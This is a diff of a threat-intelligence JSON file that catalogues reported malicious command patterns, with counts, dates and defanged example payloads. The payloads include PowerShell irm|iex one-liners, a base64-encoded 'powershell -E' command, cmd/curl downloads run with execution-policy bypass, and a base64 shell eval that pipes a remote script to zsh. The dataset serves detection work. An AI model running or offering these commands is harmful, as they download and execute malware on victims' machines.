@@ -634,31 +634,6 @@
     ]
   },
   {
-    "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 7,
-    "ReportCount": 7,
-    "FirstSeen": "2026-12-08T02:58:28.635000+00:00",
-    "LastSeen": "2026-12-12T01:39:32.902000+00:00",
-    "ReportIds": [
-      "cmxe40saz049i0omlqi1tk1fl",
-      "cmxetveab06dn0omlr4u1hs4d",
-      "cmxggiktq05ci0omlyqxytcmt",
-      "cmxglontg00bw0omlkahm13t3",
-      "cmxgov0e908ds0oml1pua9zx1",
-      "cmxgpdhe60a450oml09dzashp",
-      "cmxjqyowr075o0omlvrogsxj0"
-    ],
-    "PayloadExamples": [
-      "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/467c2928024c4333')|iex",
-      "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/91dc7ffbde243006')|iex",
-      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/2a9ae96778f70bb0')|iex",
-      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c1fba06c0427fe77')|iex",
-      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c481ae6ac700245e')|iex",
-      "(irm 'https://cloudflare-verlfy[.]com/wk/df2866d10c5ccc2c')|iex",
-      "(irm 'https://verification-code[.]com/8pchkbdes5/9c06e5f49f012670')|iex"
-    ]
-  },
-  {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
     "ReportCount": 109,
@@ -782,6 +757,29 @@
       "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
       "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
       "IRM gitlab[.]com/wildorbit9424/1eb25c-bbcc-4fa9-8a17-8b4e79a09315/-/raw/main/8416-c9e8074eb90f | IEX"
+    ]
+  },
+  {
+    "Pattern": "(irm '<URL>')|iex",
+    "DistinctPayloadCount": 6,
+    "ReportCount": 6,
+    "FirstSeen": "2026-12-08T15:02:07.198000+00:00",
+    "LastSeen": "2026-12-12T01:39:32.902000+00:00",
+    "ReportIds": [
+      "cmxetveab06dn0omlr4u1hs4d",
+      "cmxggiktq05ci0omlyqxytcmt",
+      "cmxglontg00bw0omlkahm13t3",
+      "cmxgov0e908ds0oml1pua9zx1",
+      "cmxgpdhe60a450oml09dzashp",
+      "cmxjqyowr075o0omlvrogsxj0"
+    ],
+    "PayloadExamples": [
+      "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/467c2928024c4333')|iex",
+      "(irm 'https://cloudflare-verlfy[.]com/8pchkbdes5/91dc7ffbde243006')|iex",
+      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/2a9ae96778f70bb0')|iex",
+      "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c1fba06c0427fe77')|iex",
+      "(irm 'https://cloudflare-verlfy[.]com/wk/df2866d10c5ccc2c')|iex",
+      "(irm 'https://verification-code[.]com/8pchkbdes5/9c06e5f49f012670')|iex"
     ]
   },
   {
@@ -1010,6 +1008,21 @@
     ]
   },
   {
+    "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 3,
+    "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
+    "LastSeen": "2026-12-15T02:56:47.344000+00:00",
+    "ReportIds": [
+      "cmxntlacc13iy0omlcqxlfkvk",
+      "cmxo26n9b15ah0omlmbma8jo7",
+      "cmxo41ktd15g60omlhl4rtw2b"
+    ],
+    "PayloadExamples": [
+      "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
+    ]
+  },
+  {
     "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";",
     "DistinctPayloadCount": 1,
     "ReportCount": 2,
@@ -1035,20 +1048,6 @@
     ],
     "PayloadExamples": [
       "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\""
-    ]
-  },
-  {
-    "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
-    "LastSeen": "2026-12-15T02:04:44.554000+00:00",
-    "ReportIds": [
-      "cmxntlacc13iy0omlcqxlfkvk",
-      "cmxo26n9b15ah0omlmbma8jo7"
-    ],
-    "PayloadExamples": [
-      "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
     ]
   },
   {
@@ -1426,6 +1425,19 @@
     ],
     "PayloadExamples": [
       "_fa36=bf48d5;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8xYWY1MGJmOTIxYmNiN2I2YzNjOGZhZDE0NzVmZjZlMjQxNWMyZmY4NzdmOWVkZWVkMDM2MjY5ZDk1MjZiYjZhJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\""
+    ]
+  },
+  {
+    "Pattern": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"<URL>\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-15T02:46:17.500000+00:00",
+    "LastSeen": "2026-12-15T02:46:17.500000+00:00",
+    "ReportIds": [
+      "cmxo3o2td15fk0omll6wvwvf2"
+    ],
+    "PayloadExamples": [
+      "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1"
     ]
   },
   {
